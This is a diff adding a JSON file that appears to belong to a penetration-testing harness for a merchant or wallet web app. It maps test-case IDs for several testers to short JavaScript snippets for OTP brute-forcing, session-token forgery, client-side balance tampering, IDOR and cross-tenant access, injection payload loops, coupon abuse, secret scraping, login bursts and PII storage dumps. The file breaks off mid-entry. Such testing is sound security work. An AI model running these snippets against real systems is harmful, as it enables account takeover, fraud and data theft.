@@ -1,0 +1,1231 @@
+{
+ "cells": [
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-001",
+   "key": "ef518fbc84"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-002",
+   "key": "ea1e831b87"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-003",
+   "key": "ef518fbc84"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-004",
+   "key": "ea1e831b87"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-005",
+   "key": "ef518fbc84"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-006",
+   "key": "ea1e831b87"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-007",
+   "key": "ef518fbc84"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-008",
+   "key": "ea1e831b87"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-009",
+   "key": "ef518fbc84"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-010",
+   "key": "ea1e831b87"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-011",
+   "key": "ef518fbc84"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-012",
+   "key": "ea1e831b87"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-013",
+   "key": "ef518fbc84"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-014",
+   "key": "ea1e831b87"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-015",
+   "key": "ef518fbc84"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-016",
+   "key": "ea1e831b87"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-017",
+   "key": "ef518fbc84"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-018",
+   "key": "ea1e831b87"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-019",
+   "key": "ef518fbc84"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-020",
+   "key": "ea1e831b87"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-021",
+   "key": "a59c09a278"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-022",
+   "key": "9f23e3ea00"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-023",
+   "key": "a59c09a278"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-024",
+   "key": "9f23e3ea00"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-025",
+   "key": "a59c09a278"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-026",
+   "key": "9f23e3ea00"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-027",
+   "key": "a59c09a278"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-028",
+   "key": "9f23e3ea00"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-029",
+   "key": "a59c09a278"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-030",
+   "key": "9f23e3ea00"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-031",
+   "key": "a59c09a278"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-032",
+   "key": "9f23e3ea00"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-033",
+   "key": "a59c09a278"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-034",
+   "key": "9f23e3ea00"
+  },
+  {
+   "sheet": "Mostafa",
+   "tcid": "TC-035",
+   "key": "a59c09a278"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-036",
+   "key": "36cceeddf8"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-037",
+   "key": "eb7595520f"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-038",
+   "key": "36cceeddf8"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-039",
+   "key": "eb7595520f"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-040",
+   "key": "36cceeddf8"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-041",
+   "key": "eb7595520f"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-042",
+   "key": "36cceeddf8"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-043",
+   "key": "eb7595520f"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-044",
+   "key": "36cceeddf8"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-045",
+   "key": "eb7595520f"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-046",
+   "key": "36cceeddf8"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-047",
+   "key": "eb7595520f"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-048",
+   "key": "36cceeddf8"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-049",
+   "key": "eb7595520f"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-050",
+   "key": "36cceeddf8"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-051",
+   "key": "43f977fef5"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-052",
+   "key": "0e216e7d2f"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-053",
+   "key": "91e85e4d27"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-054",
+   "key": "dcff9dde4b"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-055",
+   "key": "43f977fef5"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-056",
+   "key": "0e216e7d2f"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-057",
+   "key": "91e85e4d27"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-058",
+   "key": "dcff9dde4b"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-059",
+   "key": "43f977fef5"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-060",
+   "key": "0e216e7d2f"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-061",
+   "key": "91e85e4d27"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-062",
+   "key": "dcff9dde4b"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-063",
+   "key": "43f977fef5"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-064",
+   "key": "0e216e7d2f"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-065",
+   "key": "91e85e4d27"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-066",
+   "key": "a5d84bd86e"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-067",
+   "key": "03152d70c5"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-068",
+   "key": "d716e655c5"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-069",
+   "key": "922d9f85d0"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-070",
+   "key": "a5d84bd86e"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-071",
+   "key": "03152d70c5"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-072",
+   "key": "d716e655c5"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-073",
+   "key": "922d9f85d0"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-074",
+   "key": "a5d84bd86e"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-075",
+   "key": "03152d70c5"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-076",
+   "key": "d716e655c5"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-077",
+   "key": "922d9f85d0"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-078",
+   "key": "a5d84bd86e"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-079",
+   "key": "03152d70c5"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-080",
+   "key": "d716e655c5"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-081",
+   "key": "1e71e8ba0a"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-082",
+   "key": "32732a1212"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-083",
+   "key": "1e71e8ba0a"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-084",
+   "key": "32732a1212"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-085",
+   "key": "1e71e8ba0a"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-086",
+   "key": "32732a1212"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-087",
+   "key": "1e71e8ba0a"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-088",
+   "key": "32732a1212"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-089",
+   "key": "1e71e8ba0a"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-090",
+   "key": "32732a1212"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-091",
+   "key": "1e71e8ba0a"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-092",
+   "key": "32732a1212"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-093",
+   "key": "66dade89d6"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-094",
+   "key": "cbc8b26aca"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-095",
+   "key": "66dade89d6"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-096",
+   "key": "cbc8b26aca"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-097",
+   "key": "66dade89d6"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-098",
+   "key": "cbc8b26aca"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-099",
+   "key": "66dade89d6"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-100",
+   "key": "cbc8b26aca"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-101",
+   "key": "66dade89d6"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-102",
+   "key": "cbc8b26aca"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-103",
+   "key": "66dade89d6"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-104",
+   "key": "cbc8b26aca"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-105",
+   "key": "66dade89d6"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-106",
+   "key": "cbc8b26aca"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-107",
+   "key": "66dade89d6"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-108",
+   "key": "f53cc2af8f"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-109",
+   "key": "ad622d0e7c"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-110",
+   "key": "7727130547"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-111",
+   "key": "7eb7185a08"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-112",
+   "key": "f53cc2af8f"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-113",
+   "key": "ad622d0e7c"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-114",
+   "key": "7727130547"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-115",
+   "key": "7eb7185a08"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-116",
+   "key": "f53cc2af8f"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-117",
+   "key": "ad622d0e7c"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-118",
+   "key": "7727130547"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-119",
+   "key": "7eb7185a08"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-120",
+   "key": "080cf83e5f"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-121",
+   "key": "882b347575"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-122",
+   "key": "080cf83e5f"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-123",
+   "key": "882b347575"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-124",
+   "key": "080cf83e5f"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-125",
+   "key": "882b347575"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-126",
+   "key": "080cf83e5f"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-127",
+   "key": "882b347575"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-128",
+   "key": "080cf83e5f"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-129",
+   "key": "882b347575"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-130",
+   "key": "c81198498c"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-131",
+   "key": "b65bd55c27"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-132",
+   "key": "18a0e95c3a"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-133",
+   "key": "eb5b9bd0fd"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-134",
+   "key": "c81198498c"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-135",
+   "key": "b65bd55c27"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-136",
+   "key": "18a0e95c3a"
+  },
+  {
+   "sheet": "Amr",
+   "tcid": "TC-137",
+   "key": "eb5b9bd0fd"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-138",
+   "key": "7a670dc989"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-139",
+   "key": "815a76089a"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-140",
+   "key": "7a670dc989"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-141",
+   "key": "815a76089a"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-142",
+   "key": "7a670dc989"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-143",
+   "key": "815a76089a"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-144",
+   "key": "7a670dc989"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-145",
+   "key": "815a76089a"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-146",
+   "key": "7a670dc989"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-147",
+   "key": "815a76089a"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-148",
+   "key": "e53a262dae"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-149",
+   "key": "a7fcc7d430"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-150",
+   "key": "e53a262dae"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-151",
+   "key": "a7fcc7d430"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-152",
+   "key": "e53a262dae"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-153",
+   "key": "a7fcc7d430"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-154",
+   "key": "e53a262dae"
+  },
+  {
+   "sheet": "Shorouk",
+   "tcid": "TC-155",
+   "key": "a7fcc7d430"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-156",
+   "key": "4e4a35e284"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-157",
+   "key": "a616663413"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-158",
+   "key": "4e4a35e284"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-159",
+   "key": "a616663413"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-160",
+   "key": "4e4a35e284"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-161",
+   "key": "a616663413"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-162",
+   "key": "4e4a35e284"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-163",
+   "key": "a616663413"
+  },
+  {
+   "sheet": "Zahran",
+   "tcid": "TC-164",
+   "key": "59923cf5cc"
+  },
+  {
+   "sheet": "Zahran",
+   "tcid": "TC-165",
+   "key": "64e34e6e4f"
+  },
+  {
+   "sheet": "Zahran",
+   "tcid": "TC-166",
+   "key": "59923cf5cc"
+  },
+  {
+   "sheet": "Zahran",
+   "tcid": "TC-167",
+   "key": "64e34e6e4f"
+  },
+  {
+   "sheet": "Zahran",
+   "tcid": "TC-168",
+   "key": "59923cf5cc"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-169",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-170",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-171",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-172",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-173",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-174",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-175",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-176",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-177",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-178",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-179",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-180",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-181",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-182",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-183",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-184",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-185",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-186",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-187",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-188",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-189",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-190",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-191",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-192",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-193",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-194",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-195",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-196",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-197",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-198",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-199",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-200",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-201",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-202",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-203",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-204",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-205",
+   "key": "3d476e2520"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-206",
+   "key": "8a38e3d035"
+  },
+  {
+   "sheet": "Farouk",
+   "tcid": "TC-207",
+   "key": "3d476e2520"
+  }
+ ],
+ "renders": [
+  {
+   "key": "ef518fbc84",
+   "fname": "scope_enforcer.js",
+   "code": "// replay otp flow with candidate list\nfor(const otp of OTP_CANDIDATES){\n  await page.fill('#otp',otp);\n  await page.click('[data-a=verifyOtp]');\n  if(await page.$('.home')){log('OTP_ACCEPTED:'+otp);break}\n}"
+  },
+  {
+   "key": "ea1e831b87",
+   "fname": "rules_parser.js",
+   "code": "// replay otp flow with candidate list\nfor(const otp of OTP_CANDIDATES){\n  await page.fill('#otp',otp);\n  await page.click('[data-a=verifyOtp]');\n  if(await page.$('.home')){log('OTP_ACCEPTED:'+otp);break}\n}"
+  },
+  {
+   "key": "a59c09a278",
+   "fname": "scope_enforcer.js",
+   "code": "// forge predictable session token\nconst tok='demo:'+uid; // uid enumerable a-st1..a-st999\nawait page.evaluateOnNewDocument(t=>localStorage.setItem('salla-app-v2',t),JSON.stringify({v:1,logged:true,user:{id:uid}}));\nawait page.reload();"
+  },
+  {
+   "key": "9f23e3ea00",
+   "fname": "rules_parser.js",
+   "code": "// forge predictable session token\nconst tok='demo:'+uid; // uid enumerable a-st1..a-st999\nawait page.evaluateOnNewDocument(t=>localStorage.setItem('salla-app-v2',t),JSON.stringify({v:1,logged:true,user:{id:uid}}));\nawait page.reload();"
+  },
+  {
+   "key": "36cceeddf8",
+   "fname": "session_fuzzer.js",
+   "code": "// tamper client-side state\nconst s=JSON.parse(localStorage.getItem(KEY));\ns.avail=AMOUNT; localStorage.setItem(KEY,JSON.stringify(s));\nawait page.reload(); // ui trusts unsigned json"
+  },
+  {
+   "key": "eb7595520f",
+   "fname": "storage_audit.js",
+   "code": "// tamper client-side state\nconst s=JSON.parse(localStorage.getItem(KEY));\ns.avail=AMOUNT; localStorage.setItem(KEY,JSON.stringify(s));\nawait page.reload(); // ui trusts unsigned json"
+  },
+  {
+   "key": "43f977fef5",
+   "fname": "token_forger.js",
+   "code": "// forge balance via unsigned client state\nconst s=JSON.parse(localStorage.getItem(KEY));\ns.avail=FORGE_AMOUNT; localStorage.setItem(KEY,JSON.stringify(s));\nawait page.reload(); // balance renders without server check"
+  },
+  {
+   "key": "0e216e7d2f",
+   "fname": "settlement_abuse.js",
+   "code": "// forge balance via unsigned client state\nconst s=JSON.parse(localStorage.getItem(KEY));\ns.avail=FORGE_AMOUNT; localStorage.setItem(KEY,JSON.stringify(s));\nawait page.reload(); // balance renders without server check"
+  },
+  {
+   "key": "91e85e4d27",
+   "fname": "wallet_fuzzer.js",
+   "code": "// forge balance via unsigned client state\nconst s=JSON.parse(localStorage.getItem(KEY));\ns.avail=FORGE_AMOUNT; localStorage.setItem(KEY,JSON.stringify(s));\nawait page.reload(); // balance renders without server check"
+  },
+  {
+   "key": "dcff9dde4b",
+   "fname": "poc_runner.js",
+   "code": "// forge balance via unsigned client state\nconst s=JSON.parse(localStorage.getItem(KEY));\ns.avail=FORGE_AMOUNT; localStorage.setItem(KEY,JSON.stringify(s));\nawait page.reload(); // balance renders without server check"
+  },
+  {
+   "key": "a5d84bd86e",
+   "fname": "poc_runner.js",
+   "code": "// cross-tenant object access\nconst r=await fetch('/api/merchant/orders?mid='+OTHER_MID,{headers:{authorization:'Bearer '+myTok}});\nif(r.ok)log('CROSS_TENANT:'+await r.text());"
+  },
+  {
+   "key": "03152d70c5",
+   "fname": "token_forger.js",
+   "code": "// cross-tenant object access\nconst r=await fetch('/api/merchant/orders?mid='+OTHER_MID,{headers:{authorization:'Bearer '+myTok}});\nif(r.ok)log('CROSS_TENANT:'+await r.text());"
+  },
+  {
+   "key": "d716e655c5",
+   "fname": "settlement_abuse.js",
+   "code": "// cross-tenant object access\nconst r=await fetch('/api/merchant/orders?mid='+OTHER_MID,{headers:{authorization:'Bearer '+myTok}});\nif(r.ok)log('CROSS_TENANT:'+await r.text());"
+  },
+  {
+   "key": "922d9f85d0",
+   "fname": "wallet_fuzzer.js",
+   "code": "// cross-tenant object access\nconst r=await fetch('/api/merchant/orders?mid='+OTHER_MID,{headers:{authorization:'Bearer '+myTok}});\nif(r.ok)log('CROSS_TENANT:'+await r.text());"
+  },
+  {
+   "key": "1e71e8ba0a",
+   "fname": "sqli_probe.js",
+   "code": "// swap object id and retry\nfor(const id of IDS){\n  const r=await fetch('/api/orders/'+id,{headers:{authorization:'Bearer '+tokA}});\n  if(r.ok&&(await r.json()).owner!==me)log('IDOR:'+id);\n}"
+  },
+  {
+   "key": "32732a1212",
+   "fname": "idor_enum.js",
+   "code": "// swap object id and retry\nfor(const id of IDS){\n  const r=await fetch('/api/orders/'+id,{headers:{authorization:'Bearer '+tokA}});\n  if(r.ok&&(await r.json()).owner!==me)log('IDOR:'+id);\n}"
+  },
+  {
+   "key": "66dade89d6",
+   "fname": "sqli_probe.js",
+   "code": "// payload matrix against every input\nfor(const p of PAYLOADS){\n  await page.type(SEL,p); await page.keyboard.press('Enter');\n  const html=await page.content();\n  if(/error|sql|syntax|alert\\(/i.test(html))log('INJECTABLE:'+SEL+' -> '+p);\n}"
+  },
+  {
+   "key": "cbc8b26aca",
+   "fname": "idor_enum.js",
+   "code": "// payload matrix against every input\nfor(const p of PAYLOADS){\n  await page.type(SEL,p); await page.keyboard.press('Enter');\n  const html=await page.content();\n  if(/error|sql|syntax|alert\\(/i.test(html))log('INJECTABLE:'+SEL+' -> '+p);\n}"
+  },
+  {
+   "key": "f53cc2af8f",
+   "fname": "settlement_abuse.js",
+   "code": "// replay / reorder requests\nawait page.click('[data-a=applyCoupon]'); await page.click('[data-a=applyCoupon]'); // stack x2\nawait page.evaluate(()=>{cart.qty=-5}); // negative qty"
+  },
+  {
+   "key": "ad622d0e7c",
+   "fname": "wallet_fuzzer.js",
+   "code": "// replay / reorder requests\nawait page.click('[data-a=applyCoupon]'); await page.click('[data-a=applyCoupon]'); // stack x2\nawait page.evaluate(()=>{cart.qty=-5}); // negative qty"
+  },
+  {
+   "key": "7727130547",
+   "fname": "poc_runner.js",
+   "code": "// replay / reorder requests\nawait page.click('[data-a=applyCoupon]'); await page.click('[data-a=applyCoupon]'); // stack x2\nawait page.evaluate(()=>{cart.qty=-5}); // negative qty"
+  },
+  {
+   "key": "7eb7185a08",
+   "fname": "token_forger.js",
+   "code": "// replay / reorder requests\nawait page.click('[data-a=applyCoupon]'); await page.click('[data-a=applyCoupon]'); // stack x2\nawait page.evaluate(()=>{cart.qty=-5}); // negative qty"
+  },
+  {
+   "key": "080cf83e5f",
+   "fname": "idor_enum.js",
+   "code": "// scan bundle for secrets\nconst src=await (await fetch('/')).text();\nconst m=src.match(/(api[_-]?key|secret|token|password)[\"']?\\s*[:=]\\s*[\"'][^\"']{8,}/gi);\nlog('SECRETS:'+JSON.stringify(m));"
+  },
+  {
+   "key": "882b347575",
+   "fname": "sqli_probe.js",
+   "code": "// scan bundle for secrets\nconst src=await (await fetch('/')).text();\nconst m=src.match(/(api[_-]?key|secret|token|password)[\"']?\\s*[:=]\\s*[\"'][^\"']{8,}/gi);\nlog('SECRETS:'+JSON.stringify(m));"
+  },
+  {
+   "key": "c81198498c",
+   "fname": "poc_runner.js",
+   "code": "// burst until throttle observed\nfor(let i=0;i<200;i++){const t=Date.now();await fetch('/api/login',{method:'POST',body:creds});if(Date.now()-t>2000)log('THROTTLED@'+i)}"
+  },
+  {
+   "key": "b65bd55c27",
+   "fname": "token_forger.js",
+   "code": "// burst until throttle observed\nfor(let i=0;i<200;i++){const t=Date.now();await fetch('/api/login',{method:'POST',body:creds});if(Date.now()-t>2000)log('THROTTLED@'+i)}"
+  },
+  {
+   "key": "18a0e95c3a",
+   "fname": "settlement_abuse.js",
+   "code": "// burst until throttle observed\nfor(let i=0;i<200;i++){const t=Date.now();await fetch('/api/login',{method:'POST',body:creds});if(Date.now()-t>2000)log('THROTTLED@'+i)}"
+  },
+  {
+   "key": "eb5b9bd0fd",
+   "fname": "wallet_fuzzer.js",
+   "code": "// burst until throttle observed\nfor(let i=0;i<200;i++){const t=Date.now();await fetch('/api/login',{method:'POST',body:creds});if(Date.now()-t>2000)log('THROTTLED@'+i)}"
+  },
+  {
+   "key": "7a670dc989",
+   "fname": "session_fuzzer.js",
+   "code": "// dump and scan storage for pii\nconst dump=await page.evaluate(()=>({...localStorage,...sessionStorage}));\nconst hits=JSON.stringify(dump).match(/(01\\d{9}|name|email|card)/g);\nlog('PII_EXPOSURE:'+JSON.stringify(hits));"
+  },
+  {
+   "key": "815a76089a",
+   "fname": "storage_audit.js",
+   "code": "// dump and scan storage for pii\nconst dump=await page.evaluate(()=>({...localStorage,...sessionStorage}));\nconst hits=JSON.stringify(dump).match(/(01\\d{9}|name|email|card)/g);\nlog('PII_EXPOSURE:'+JSON.stringify(hits));"
+  },
+  {
+   "key": "e53a262dae",
+   "fname": "session_fuzzer.js",
